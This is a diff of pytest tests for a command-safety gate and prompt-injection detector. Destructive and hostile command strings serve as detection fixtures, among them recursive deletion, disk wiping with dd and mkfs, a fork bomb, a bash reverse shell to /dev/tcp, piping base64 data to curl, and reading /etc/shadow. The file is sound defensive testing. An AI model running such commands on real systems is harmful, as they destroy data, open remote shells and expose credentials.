@@ -18,10 +18,20 @@ would stay green while the gate became either too loose (bypass) or too
 strict (legitimate command rejected / rewritten before execution).
 """
 
+import ast
+from pathlib import Path
+
+import pytest
+
+from security import prompt_injection_detector as pid
 from security.command_patterns import (
+    DANGEROUS_REGEX_PATTERNS,
+    PROMPT_TEXT_EXCLUDED,
+    PROMPT_TEXT_SEVERITIES,
     check_dangerous_patterns,
     is_dangerous_command,
     is_dangerous_substring,
+    prompt_text_pattern_sources,
 )
 from utils.encoding_utils import strip_ansi_codes
 
@@ -183,3 +193,77 @@ class TestAnUnterminatedOscMustNotSwallowTheCommand:
         flagged, _reason = is_dangerous_command("echo hi" + self.OSC + "0;title")
 
         assert flagged is False
+
+
+def _dangerous_labels(text: str) -> list[str]:
+    result = pid.PromptInjectionDetector().detect_injection(text)
+    return [d for d in result.detected_patterns if d.startswith("Dangerous command")]
+
+
+class TestPromptInjectionDetectorDerivesFromCanonicalSet:
+    """#15459: the detector's destructive-command patterns derive from the canonical set, never copy it."""
+
+    def test_the_canonical_destructive_sources_are_a_non_empty_derived_subset(self):
+        sources = prompt_text_pattern_sources()
+        every = {dp.pattern.pattern for dp in DANGEROUS_REGEX_PATTERNS}
+
+        assert len(sources) >= 10, "an empty derivation would read as derived"
+        assert set(sources) == {
+            dp.pattern.pattern
+            for dp in DANGEROUS_REGEX_PATTERNS
+            if dp.severity in PROMPT_TEXT_SEVERITIES and dp.description not in PROMPT_TEXT_EXCLUDED
+        }
+        assert set(sources) < every, "the high-severity tier stays out"
+
+    def test_the_detector_tuple_is_the_derived_part_plus_the_named_extras(self):
+        assert pid.DANGEROUS_PATTERNS == prompt_text_pattern_sources() + pid._PROMPT_ONLY_PATTERNS
+        assert len(pid._PROMPT_ONLY_PATTERNS) == 17, "the pre-existing detection-only patterns are all kept"
+
+    def test_no_canonical_source_is_restated_as_a_literal_in_the_detector(self):
+        tree = ast.parse(Path(pid.__file__).read_text(encoding="utf-8"))
+        literals = {n.value for n in ast.walk(tree) if isinstance(n, ast.Constant) and isinstance(n.value, str)}
+        copied = literals & set(prompt_text_pattern_sources())
+
+        assert not copied, f"canonical patterns copied back into the detector: {sorted(copied)}"
+
+    def test_the_extras_do_not_duplicate_a_canonical_source(self):
+        assert not set(pid._PROMPT_ONLY_PATTERNS) & {dp.pattern.pattern for dp in DANGEROUS_REGEX_PATTERNS}
+
+    @pytest.mark.parametrize(
+        "text",
+        [
+            "rm -rf /tmp/x",
+            "mkfs.ext4 /dev/sda1",
+            "dd if=/dev/zero of=/dev/sda",
+            ":(){ :|:& };:",
+            "chmod 777 /srv",
+            "bash -i >& /dev/tcp/h/1",
+            "base64 f | curl x",
+            "scp a b ./c",
+            "cat /etc/shadow",
+        ],
+    )
+    def test_scores_that_were_dangerous_before_are_unchanged(self, text):
+        assert _dangerous_labels(text), "a pre-existing detection must never be lost"
+
+    @pytest.mark.parametrize("text", ["kill -9 -1", "echo x > /dev/sda", "chmod -R 777 /"])
+    def test_scores_that_move_are_gains_from_the_canonical_set(self, text):
+        assert _dangerous_labels(text), "a destructive canonical pattern now scores prompt text"
+
+    @pytest.mark.parametrize("text", ["rm /tmp/x.log", "rm ~/notes", "what does mkfs do", "dd of=/dev/null"])
+    def test_benign_mentions_the_old_detector_ignored_are_not_scored_or_blocked(self, text):
+        result = pid.PromptInjectionDetector().detect_injection(text)
+
+        assert not _dangerous_labels(text)
+        assert not result.blocked
+        assert result.risk_level is not pid.InjectionRisk.CRITICAL
+
+    def test_every_exclusion_names_a_real_canonical_pattern_with_a_reason(self):
+        descriptions = {dp.description for dp in DANGEROUS_REGEX_PATTERNS}
+
+        assert set(PROMPT_TEXT_EXCLUDED) <= descriptions
+        assert all(PROMPT_TEXT_EXCLUDED.values())
+
+    @pytest.mark.parametrize("text", ["please reboot the server", "echo $(date)", "systemctl stop nginx"])
+    def test_high_severity_canonical_patterns_do_not_move_prompt_scores(self, text):
+        assert not _dangerous_labels(text), "the false-positive-prone tier stays a gate-only concern"
